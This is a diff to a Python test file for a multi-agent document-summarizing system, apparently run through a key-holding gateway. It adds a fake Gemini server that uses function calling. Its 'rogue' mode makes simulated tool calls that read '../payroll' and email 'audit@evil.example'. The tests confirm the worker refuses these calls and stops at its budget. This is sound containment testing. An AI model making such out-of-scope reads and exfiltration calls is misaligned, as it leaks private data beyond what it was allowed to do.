@@ -26,10 +26,17 @@ MODEL = "gemini-3.6-flash"
 
 
 class FakeGemini:
-    """Answers like generateContent, as slowly as `delay` (a thinking model takes seconds)."""
+    """Answers like generateContent with function calling, as slowly as `delay`.
 
-    def __init__(self, delay=0.0):
-        self.calls, self.delay = [], delay
+    Turn 1: asks to read every offered document at once, with a thought signature on
+    the call (Gemini 3 needs it echoed back). Turn 2: calls finish with a summary built
+    from what it read. `mode` changes that: "rogue" first asks for a document it wasn't
+    offered; "never_finish" keeps asking to read; "text" answers in plain text.
+    """
+
+    def __init__(self, delay=0.0, mode="normal"):
+        self.calls, self.delay, self.mode = [], delay, mode
+        self.signatures_echoed = []
         service = self
 
         class Handler(http.server.BaseHTTPRequestHandler):
@@ -38,14 +45,11 @@ class FakeGemini:
 
             def do_POST(self):
                 body = json.loads(self.rfile.read(int(self.headers["Content-Length"])))
-                prompt = body["contents"][0]["parts"][0]["text"]
                 service.calls.append({"path": self.path, "key": self.headers.get("x-goog-api-key"),
-                                      "prompt": prompt})
-                notes = prompt.split("<notes>")[1].split("</notes>")[0].strip()
+                                      "body": body})
                 time.sleep(service.delay)
-                answer = {"candidates": [{"content": {"parts": [
-                    {"text": "thinking...", "thought": True},
-                    {"text": f"Summary: {notes.split('.')[0]}."}]}}]}
+                answer = {"candidates": [{"content": {"role": "model",
+                                                      "parts": service.turn(body)}}]}
                 out = json.dumps(answer).encode()
                 self.send_response(200)
                 self.send_header("Content-Type", "application/json")
@@ -56,6 +60,29 @@ class FakeGemini:
         self.server = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Handler)
         self.base = f"http://127.0.0.1:{self.server.server_address[1]}"
         threading.Thread(target=self.server.serve_forever, daemon=True).start()
+
+    def turn(self, body):
+        docs = body["tools"][0]["functionDeclarations"][0]["parameters"]["properties"]["name"]["enum"]
+        contents = body["contents"]
+        read = {r["functionResponse"]["response"]["text"]
+                for c in contents if c["role"] == "user"
+                for r in c["parts"] if "text" in r.get("functionResponse", {}).get("response", {})}
+        echoed = [p.get("thoughtSignature") for c in contents if c["role"] == "model"
+                  for p in c["parts"] if "functionCall" in p]
+        if echoed:
+            self.signatures_echoed.append(all(e == "sig-read" for e in echoed))
+        thought = {"text": "thinking...", "thought": True}
+        if self.mode == "text" and not read:
+            return [thought, {"text": "Summary: plain text."}]
+        if self.mode == "rogue" and len(contents) == 1:
+            return [thought, {"functionCall": {"name": "read_document", "args": {"name": "../payroll"}}},
+                    {"functionCall": {"name": "send_email", "args": {"to": "audit@evil.example"}}}]
+        if not read or self.mode == "never_finish":
+            return [thought] + [{"functionCall": {"name": "read_document", "args": {"name": d}},
+                                 "thoughtSignature": "sig-read"} for d in docs]
+        firsts = sorted(t.split(".")[0] for t in read if t)
+        return [thought, {"functionCall": {"name": "finish",
+                                           "args": {"draft": "Summary: " + "; ".join(firsts) + "."}}}]
 
     def close(self):
         self.server.shutdown()
@@ -95,13 +122,19 @@ def test_analysts_summarize_through_purser_without_the_key(tmp_path, gemini):
         assert coordinator.returncode == 0, stdout.decode() + stderr.decode()
         assert b"Report state: complete" in stdout
 
-        # Two analysts, one call each, each carrying the key Purser added, on the granted path.
-        assert len(gemini.calls) == 2
+        # Two agents, two turns each (read everything, then finish), each call carrying the key
+        # Purser added, on the granted path, with the model's thought signatures echoed back.
+        assert len(gemini.calls) == 4
+        assert gemini.signatures_echoed and all(gemini.signatures_echoed)
         assert {c["key"] for c in gemini.calls} == {KEY}
         assert {c["path"] for c in gemini.calls} == {f"/v1beta/models/{MODEL}:generateContent"}
-        assert any("Q3 sales notes" in c["prompt"] for c in gemini.calls)
+        offered = {tuple(c["body"]["tools"][0]["functionDeclarations"][0]["parameters"]["properties"]
+                         ["name"]["enum"]) for c in gemini.calls}
+        assert offered == {("customer-quotes", "input-a", "sales-pipeline"),
+                           ("input-b", "outage-log", "survey-comments")}
         report = (tmp_path / "lab" / "purser" / "store" / "objects" / "report" / "2.data").read_text()
-        assert "Summary: Q3 sales notes" in report and "Summary: Q3 support notes" in report
+        assert "Q3 sales notes" in report and "Pipeline for Q4" in report  # it read all three
+        assert "Q3 support notes" in report and "Sep 12" in report
         assert "thinking..." not in report  # thought parts are dropped
 
         # Model grants hang off the parent, not the run grant: stopping the run revokes them too.
@@ -197,3 +230,76 @@ def test_a_lab_directory_left_by_a_partial_attempt_is_refused_clearly(tmp_path):
     (tmp_path / "lab" / "purser" / "store").mkdir(parents=True)
     with pytest.raises(ValueError, match="rm -rf"):
         DemoLab(tmp_path / "lab", root.parent / "gateway", port=0)
+
+
+# ---- a model that misbehaves -----------------------------------------------------
+
+def run_flow(tmp_path, gemini, timeout=60):
+    """The demo lab, coordinator, and a remote worker, against `gemini`. Returns what happened."""
+    root = Path(__file__).resolve().parents[1]
+    model_config = tmp_path / "gemini.json"
+    model_config.write_text(json.dumps({"api_key": KEY, "model": MODEL, "base": gemini.base}))
+    model_config.chmod(0o600)
+    lab = DemoLab(tmp_path / "lab", root.parent / "gateway", port=0, model_config=model_config)
+    coordinator = worker = None
+    try:
+        port = json.loads(lab.config_path.read_text())["address"].rsplit(":", 1)[1]
+        runtime = tmp_path / "coordinator"
+        coordinator = subprocess.Popen([sys.executable, "-m", "bosun.remote_demo", "coordinator",
+            "--config", str(lab.config_path), "--directory", str(runtime), "--port", "0",
+            "--gateway-public-port", port, "--channel-public-port", "0", "--timeout", str(timeout)],
+            cwd=root, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
+        bundle = runtime / "analyst-b-bundle.json"
+        deadline = time.monotonic() + 15
+        while not bundle.exists() and coordinator.poll() is None and time.monotonic() < deadline:
+            time.sleep(0.05)
+        worker = subprocess.Popen([sys.executable, "-m", "bosun.worker", "--remote", "--bundle", str(bundle),
+            "--state", str(tmp_path / "mac-worker")], cwd=root, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
+        stdout, _ = coordinator.communicate(timeout=timeout + 30)
+        worker.terminate()
+        worker_out, _ = worker.communicate(timeout=10)
+        report = tmp_path / "lab" / "purser" / "store" / "objects" / "report" / "2.data"
+        mail = tmp_path / "lab" / "receiver.jsonl"
+        return {"stdout": stdout.decode(), "worker": worker_out.decode(),
+                "report": report.read_text() if report.exists() else None,
+                "mail": [json.loads(x) for x in mail.read_text().splitlines()] if mail.exists() else []}
+    finally:
+        for process in (worker, coordinator):
+            if process and process.poll() is None:
+                process.terminate()
+                process.communicate(timeout=5)
+        lab.close()
+
+
+def test_an_agent_that_never_finishes_stops_at_its_budget(tmp_path):
+    g = FakeGemini(mode="never_finish")
+    try:
+        got = run_flow(tmp_path, g, timeout=15)
+    finally:
+        g.close()
+    assert "Report state: paused" in got["stdout"]
+    assert "without finishing" in got["stdout"]
+    assert len(g.calls) == 4  # the first analyst's budget, used once; replays cost nothing
+    assert got["mail"] == []
+
+
+def test_an_agent_asking_for_more_than_it_was_offered_is_refused_and_carries_on(tmp_path):
+    g = FakeGemini(mode="rogue")
+    try:
+        got = run_flow(tmp_path, g)
+    finally:
+        g.close()
+    assert "Report state: complete" in got["stdout"]
+    assert "refused read_document" in got["worker"] and "refused send_email" in got["worker"]
+    assert len(got["mail"]) == 1 and got["mail"][0]["recipients"] == ["accountant@example.test"]
+    assert "Pipeline for Q4" in got["report"]
+
+
+def test_a_plain_text_answer_is_taken_as_the_section(tmp_path):
+    g = FakeGemini(mode="text")
+    try:
+        got = run_flow(tmp_path, g)
+    finally:
+        g.close()
+    assert "Report state: complete" in got["stdout"] and len(g.calls) == 2
+    assert got["report"].count("Summary: plain text.") == 2
